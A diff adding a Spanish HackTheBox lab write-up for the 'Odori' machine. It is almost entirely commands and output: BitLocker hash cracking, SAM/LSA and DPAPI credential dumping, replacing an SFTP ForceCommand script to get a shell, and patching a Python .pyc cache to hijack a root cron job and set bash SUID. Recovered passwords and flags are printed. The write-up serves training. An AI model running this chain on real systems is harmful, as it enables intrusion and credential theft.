@@ -1,0 +1,421 @@
+---
+type: writeup
+title: Odori
+description: Odori es una máquina Linux de dificultad media que requiere acceder a una imagen de disco cifrada con BitLocker para recuperar credenciales protegidas con DPAPI. Además, utilizaremos SFTP para eludir las restricciones de inicio de sesión y manipularemos un archivo de caché de Python para obtener privilegios de administrador.
+lang: es
+draft: true
+image: ../../../../images/writeups/hackthebox/machines/odori/odori.png
+platform: hackthebox
+url: https://app.hackthebox.com/machines/Odori
+difficulty: medium
+os: linux
+hints: []
+tags: []
+---
+
+```bash
+sudo nmap -p- -sS --min-rate 5000 -Pn -n -vv -oA nmap/odori 10.129.234.54
+```
+
+```plaintext
+PORT    STATE SERVICE      REASON
+22/tcp  open  ssh          syn-ack ttl 63
+139/tcp open  netbios-ssn  syn-ack ttl 63
+445/tcp open  microsoft-ds syn-ack ttl 63
+```
+
+```bash
+nmap -p 22,139,445 -sCV -oA nmap/openports 10.129.234.54
+```
+
+```plaintext
+PORT    STATE SERVICE     VERSION
+22/tcp  open  ssh         OpenSSH 8.9p1 Ubuntu 3ubuntu0.15 (Ubuntu Linux; protocol 2.0)
+| ssh-hostkey:
+|   256 33:6a:5a:1f:35:95:4f:47:78:f4:5e:81:1b:ac:0e:af (ECDSA)
+|_  256 62:a0:e7:ec:de:21:8d:83:cd:72:cc:7b:fa:9f:7f:15 (ED25519)
+139/tcp open  netbios-ssn Samba smbd 4
+445/tcp open  netbios-ssn Samba smbd 4
+Service Info: OS: Linux; CPE: cpe:/o:linux:linux_kernel
+
+Host script results:
+|_nbstat: NetBIOS name: ODORI, NetBIOS user: <unknown>, NetBIOS MAC: <unknown> (unknown)
+| smb2-security-mode:
+|   3.1.1:
+|_    Message signing enabled but not required
+| smb2-time:
+|   date: 2026-11-29T01:36:18
+|_  start_date: N/A
+```
+
+```powershell
+VBoxManage.exe clonemedium disk "file02.vmdk" "file02.vhdx" --format VHD
+0%...10%...20%...30%...40%...50%...60%...70%...80%...90%...100%
+Clone medium created in format 'VHD'. UUID: 01865246-7524-4572-9559-8b790bc988fd
+```
+
+```powershell
+Mount-DiskImage -ImagePath "C:\Users\esteb\Downloads\file02.vhd"
+
+Attached          : True
+BlockSize         : 2097152
+DevicePath        : \\.\PhysicalDrive3
+FileSize          : 20072589824
+ImagePath         : C:\Users\esteb\Downloads\file02.vhd
+LogicalSectorSize : 512
+Number            : 3
+Size              : 21474836480
+StorageType       : 2
+PSComputerName    :
+```
+
+```powershell
+manage-bde -status
+BitLocker Drive Encryption: Configuration Tool version 10.0.26100
+Copyright (C) 2013 Microsoft Corporation. All rights reserved.
+
+Disk volumes that can be protected with
+BitLocker Drive Encryption:
+Volume C: []
+[OS Volume]
+
+    Size:                 930.39 GB
+    BitLocker Version:    None
+    Conversion Status:    Fully Decrypted
+    Percentage Encrypted: 0.0%
+    Encryption Method:    None
+    Protection Status:    Protection Off
+    Lock Status:          Unlocked
+    Identification Field: None
+    Key Protectors:       None Found
+
+Volume \\?\Volume{660ce602-f41e-486a-99bd-47d62f095b0c}\ [Label Unknown]
+[Data Volume]
+
+    Size:                 Unknown GB
+    BitLocker Version:    2.0
+    Conversion Status:    Unknown
+    Percentage Encrypted: Unknown%
+    Encryption Method:    XTS-AES 128
+    Protection Status:    Unknown
+    Lock Status:          Locked
+    Identification Field: Unknown
+    Automatic Unlock:     Disabled
+    Key Protectors:
+        Numerical Password
+        Password
+```
+
+```bash
+bitlocker2john -i file02.vmdk | tee hash
+```
+
+```plaintext
+Signature found at 0x330003
+Version: 8
+Invalid version, looking for a signature with valid version...
+
+Signature found at 0x25c00000
+Version: 2 (Windows 7 or later)
+
+VMK entry found at 0x25c000f2
+
+VMK encrypted with Recovery Password found at 0x25c00114
+Searching AES-CCM from 0x25c00130
+Trying offset 0x25c001c3....
+VMK encrypted with AES-CCM!!
+
+VMK entry found at 0x25c0027e
+
+VMK encrypted with User Password found at 25c002a0
+VMK encrypted with AES-CCM
+Encrypted device file02.vmdk opened, size 19122MB
+Salt: 0e51a3612966f798a7c1453cc00c17fb
+RP Nonce: a054f9580964db0107000000
+RP MAC: 8f21deeb81c915a00826ec90fc8058ab
+RP VMK: 4d3e0fafb11edbc2b692479fc186f348ed9735f1201614b627dc226ec18d718c96a2ac91bea03e84d36e88da
+
+UP Nonce: e0ff381f1d64db010c000000
+UP MAC: 5cefbde7d7788cb3dcec4313763d63a0
+UP VMK: 283b20ae436e5143bad910d6a944f70314914437ea65feadcef0d03418abb50757302fc9093e321cdee965a5
+
+
+User Password hash:
+$bitlocker$0$16$b303ee2dfde14680034ffeeb510b5d65$1048576$12$e0ff381f1d64db010c000000$60$5cefbde7d7788cb3dcec4313763d63a0283b20ae436e5143bad910d6a944f70314914437ea65feadcef0d03418abb50757302fc9093e321cdee965a5
+Hash type: User Password with MAC verification (slower solution, no false positives)
+$bitlocker$1$16$b303ee2dfde14680034ffeeb510b5d65$1048576$12$e0ff381f1d64db010c000000$60$5cefbde7d7788cb3dcec4313763d63a0283b20ae436e5143bad910d6a944f70314914437ea65feadcef0d03418abb50757302fc9093e321cdee965a5
+Hash type: Recovery Password fast attack
+$bitlocker$2$16$0e51a3612966f798a7c1453cc00c17fb$1048576$12$a054f9580964db0107000000$60$8f21deeb81c915a00826ec90fc8058ab4d3e0fafb11edbc2b692479fc186f348ed9735f1201614b627dc226ec18d718c96a2ac91bea03e84d36e88da
+Hash type: Recovery Password with MAC verification (slower solution, no false positives)
+$bitlocker$3$16$0e51a3612966f798a7c1453cc00c17fb$1048576$12$a054f9580964db0107000000$60$8f21deeb81c915a00826ec90fc8058ab4d3e0fafb11edbc2b692479fc186f348ed9735f1201614b627dc226ec18d718c96a2ac91bea03e84d36e88da
+```
+
+```bash
+john --format=bitlocker hash /usr/share/wordlists/seclists/Passwords/Leaked-Databases/rockyou.txt
+```
+
+```plaintext
+Note: This format may emit false positives, so it will keep trying even after finding a possible candidate.
+Warning: invalid UTF-8 seen reading /usr/share/wordlists/seclists/Passwords/Leaked-Databases/rockyou.txt
+Using default input encoding: UTF-8
+Loaded 2 password hashes with 2 different salts (BitLocker, BitLocker [SHA-256 AES 32/64])
+Cost 1 (iteration count) is 1048576 for all loaded hashes
+Will run 4 OpenMP threads
+Note: Minimum length forced to 8 by format
+Proceeding with single, rules:Single
+Press 'q' or Ctrl-C to abort, 'h' for help, almost any other key for status
+Almost done: Processing the remaining buffered candidate passwords, if any.
+Proceeding with wordlist:/usr/share/john/password.lst
+Enabling duplicate candidate password suppressor using 256 MiB
+Failed to use huge pages (not pre-allocated via sysctl? that's fine)
+123456789        (?)
+123456789        (?)
+```
+
+```powershell
+manage-bde -unlock "\\?\Volume{660ce602-f41e-486a-99bd-47d62f095b0c}\" -Password
+BitLocker Drive Encryption: Configuration Tool version 10.0.26100
+Copyright (C) 2013 Microsoft Corporation. All rights reserved.
+
+Enter the password to unlock this volume:
+
+The password successfully unlocked volume \\?\Volume{660ce602-f41e-486a-99bd-47d62f095b0c}\.
+```
+
+```powershell
+Get-Partition -DiskNumber 3 | Where-Object {$_.Type -eq "Basic"} | Set-Partition -NewDriveLetter E
+```
+
+```powershell
+mkdir C:\Users\esteb\Downloads\hives
+copy E:\Windows\System32\config\SAM C:\Users\esteb\Downloads\hives\
+copy E:\Windows\System32\config\SYSTEM C:\Users\esteb\Downloads\hives\
+copy E:\Windows\System32\config\SECURITY C:\Users\esteb\Downloads\hives\
+```
+
+```powershell
+python3 -m http.server
+```
+
+```bash
+mkdir hives
+```
+
+```bash
+wget http://192.168.1.33:8000/SAM http://192.168.1.33:8000/SYSTEM http://192.168.1.33:8000/SECURITY
+```
+
+```bash
+secretsdump.py -sam SAM -system SYSTEM -security SECURITY LOCAL
+Impacket v0.13.1 - Copyright Fortra, LLC and its affiliated companies
+
+[*] Target system bootKey: 0xed44fa9df4c6a93d1ebe33bff5083393
+[*] Dumping local SAM hashes (uid:rid:lmhash:nthash)
+Administrator:500:aad3b435b51404eeaad3b435b51404ee:b56b03d0393ad23e2a893f1c754b0719:::
+Guest:501:aad3b435b51404eeaad3b435b51404ee:31d6cfe0d16ae931b73c59d7e0c089c0:::
+DefaultAccount:503:aad3b435b51404eeaad3b435b51404ee:31d6cfe0d16ae931b73c59d7e0c089c0:::
+WDAGUtilityAccount:504:aad3b435b51404eeaad3b435b51404ee:63d7c1f6a1a8378eba2ee87246bf7140:::
+svc_backup:1000:aad3b435b51404eeaad3b435b51404ee:be3071bd4cce75e2bbd3c79c7ec5380e:::
+[*] Dumping cached domain logon information (domain/username:hash)
+[*] Dumping LSA Secrets
+[*] DPAPI_SYSTEM
+dpapi_machinekey:0xb7db177e591e961acac578175c1139626e36b40b
+dpapi_userkey:0xe72f58588ec7fe6a0733db679d91fee53a3a1896
+[*] NL$KM
+ 0000   E1 18 0C E9 50 D9 C9 D9  98 05 1A 78 D3 75 6F D7   ....P......x.uo.
+ 0010   90 18 8F 7E E4 78 44 64  EF BA 43 E6 24 78 60 47   ...~.xDd..C.$x`G
+ 0020   79 1E A8 B2 BC 1C 51 8B  E2 21 4D 7E 25 7F 39 75   y.....Q..!M~%.9u
+ 0030   77 9F 39 E0 D3 C8 78 72  A9 88 6E 05 A2 42 1B 7F   w.9...xr..n..B..
+NL$KM:e1180ce950d9c9d998051a78d3756fd790188f7ee4784464efba43e624786047791ea8b2bc1c518be2214d7e257f3975779f39e0d3c87872a9886e05a2421b7f
+[*] Cleaning up...
+```
+
+```powershell
+mkdir C:\Users\esteb\Downloads\dpapi
+robocopy E:\Windows\System32\config\systemprofile\AppData\Local\Microsoft\Credentials C:\Users\esteb\Downloads\dpapi\Creds /A+:SH /E
+robocopy E:\Windows\System32\Microsoft\Protect\S-1-5-18 C:\Users\esteb\Downloads\dpapi\Protect /E
+
+```
+
+```bash
+wget http://192.168.1.33:8000/dpapi.zip
+```
+
+```bash
+dpapi.py masterkey -file dpapi/Protect/User/4d0608b6-2a96-4d6b-9c81-b03c91485ea6 -key 0xe72f58588ec7fe6a0733db679d91fee53a3a1896
+Impacket v0.13.1 - Copyright Fortra, LLC and its affiliated companies
+
+[MASTERKEYFILE]
+Version     :        2 (2)
+Guid        : 4d0608b6-2a96-4d6b-9c81-b03c91485ea6
+Flags       :        6 (6)
+Policy      :        0 (0)
+MasterKeyLen: 000000b0 (176)
+BackupKeyLen: 00000090 (144)
+CredHistLen : 00000014 (20)
+DomainKeyLen: 00000000 (0)
+
+Decrypted key with key provided
+Decrypted key: 0x52ae529932f5e2e202767925bac426b12c47041d29fc5e43f3f783a52dcc4b3fa0df61edba289b058e904f2b97094a4e32a99c34b7b4e58f5212cdb2a6917c30
+```
+
+```bash
+dpapi.py masterkey -file dpapi/Protect/User/bb3025a7-e7d7-405e-bb83-13113f771deb -key 0xe72f58588ec7fe6a0733db679d91fee53a3a1896
+Impacket v0.13.1 - Copyright Fortra, LLC and its affiliated companies
+
+[MASTERKEYFILE]
+Version     :        2 (2)
+Guid        : bb3025a7-e7d7-405e-bb83-13113f771deb
+Flags       :        6 (6)
+Policy      :        0 (0)
+MasterKeyLen: 000000b0 (176)
+BackupKeyLen: 00000090 (144)
+CredHistLen : 00000014 (20)
+DomainKeyLen: 00000000 (0)
+
+Decrypted key with key provided
+Decrypted key: 0xcf24245f66aefb9ec1e5c28e9d2a326308cbf8c7cc610e0913566e01019fb6ee29dd7978c14d9f408e49743340aa634db7823c97a9fee8c2804868d08101865c
+```
+
+```bash
+dpapi.py credential -file Creds/FB28D44A1080F4C10BF3530DD6D7B9E1 -key 0xcf24245f66aefb9ec1e5c28e9d2a326308cbf8c7cc610e0913566e01019fb6ee29dd7978c14d9f408e49743340aa634db7823c97a9fee8c2804868d08101865c
+Impacket v0.13.1 - Copyright Fortra, LLC and its affiliated companies
+
+[CREDENTIAL]
+LastWritten : 2025-01-11 13:27:40+00:00
+Flags       : 0x00000030 (CRED_FLAGS_REQUIRE_CONFIRMATION|CRED_FLAGS_WILDCARD_MATCH)
+Persist     : 0x00000002 (CRED_PERSIST_LOCAL_MACHINE)
+Type        : 0x00000002 (CRED_TYPE_DOMAIN_PASSWORD)
+Target      : Domain:batch=TaskScheduler:Task:{EB952370-3B64-45F3-814D-6F47F413A8D8}
+Description :
+Unknown     :
+Username    : FILE02\svc_backup
+Unknown     : Napping2Curator
+```
+
+```bash
+sftp -o KexAlgorithms=curve25519-sha256 svc_backup@10.129.234.54
+```
+
+```bash
+get /etc/ssh/sshd_config
+```
+
+```bash
+cat sshd_config
+
+<SNIP>
+
+Match group svc_backup
+	#ChrootDirectory /backup
+	ForceCommand /opt/restrict /home/%u
+	AllowTcpForwarding no
+```
+
+```bash
+get /opt/restrict
+```
+
+```bash
+cat restrict
+#!/bin/bash
+
+/usr/lib/openssh/sftp-server -d $1
+```
+
+```bash
+nano restrict
+#!/bin/bash
+
+#/usr/lib/openssh/sftp-server -d $1
+bash
+```
+
+```bash
+put restrict
+```
+
+```bash
+ssh svc_backup@10.129.234.54
+```
+
+```bash
+cat user.txt
+23ed7442173b1df733a11c46e138bcc1
+```
+
+```bash
+./pspy
+<SNIP>
+2026/11/29 16:21:14 CMD: UID=0     PID=1      | /sbin/init
+2026/11/29 16:22:01 CMD: UID=0     PID=2819   | /usr/sbin/CRON -f -P
+2026/11/29 16:22:01 CMD: UID=0     PID=2821   | python3 /opt/archiver/app.py
+2026/11/29 16:22:01 CMD: UID=0     PID=2820   | /bin/sh -c python3 /opt/archiver/app.py
+2026/11/29 16:22:15 CMD: UID=0     PID=2822   | (sm-agent)
+<SNIP>
+```
+
+```bash
+cat /opt/archiver/app.py
+import os
+from datetime import datetime, timedelta
+from helper import tar_and_move_files
+
+backup_dir = '/backup'
+archive_dir = '/archive'
+threshold_date = datetime.now() - timedelta(days=3*365)
+
+def scan_and_archive_files():
+    if not os.path.exists(archive_dir):
+        os.makedirs(archive_dir)
+    for root, dirs, files in os.walk(backup_dir):
+        for file in files:
+            file_path = os.path.join(root, file)
+            file_mod_time = datetime.fromtimestamp(os.path.getmtime(file_path))
+            if file_mod_time < threshold_date:
+                print(f'Moving {file_path} to archive...')
+                tar_and_move_files(file_path, archive_dir)
+            else:
+                print(f'{file_path} is not old enough to archive.')
+
+if __name__ == '__main__':
+    scan_and_archive_files()
+```
+
+```bash
+cat /opt/archiver/helper.py
+import os
+import subprocess
+from datetime import datetime
+
+def tar_and_move_files(file_path, archive_dir):
+    current_date = datetime.now().strftime('%Y-%m-%d')
+    tar_filename = os.path.join(archive_dir, f'{current_date}_{os.path.basename(file_path)}.tar.gz')
+    subprocess.Popen(["/usr/bin/tar", "-czf", tar_filename, "-C", os.path.dirname(file_path), os.path.basename(file_path)])
+    os.remove(file_path)
+```
+
+```bash
+ls -la /opt/archiver/
+total 20
+drwxr-xr-x 3 root root 4096 Apr 24  2026 .
+drwxr-xr-x 3 root root 4096 Apr 24  2026 ..
+-rw-r--r-- 1 root root  812 Jan 11  2025 app.py
+-rw-r--r-- 1 root root  412 Jan 16  2025 helper.py
+drwxr-xrwx 2 root root 4096 Apr 24  2026 __pycache__
+```
+
+```bash
+sed -i 's|/usr/bin/tar|/tmp/bin/tar|' /opt/archiver/__pycache__/helper.cpython-310.pyc
+svc_backup@odori:~$ nano /tmp/bin/tar
+svc_backup@odori:~$ chmod +x /tmp/bin/tar
+svc_backup@odori:~$ touch -d '2015-08-09 13:38:36.000000000 +0000' /backup/ancient
+svc_backup@odori:~$ ls -l /bin/bash
+-rwsr-xr-x 1 root root 1396520 Mar 14  2024 /bin/bash
+svc_backup@odori:~$ /bin/bash -p
+bash-5.1# cd /root
+bash-5.1# ls
+root.txt  snap
+bash-5.1# cat root.txt
+a5649fa9f43d4082ab6cf4f278fc4f0b
+```
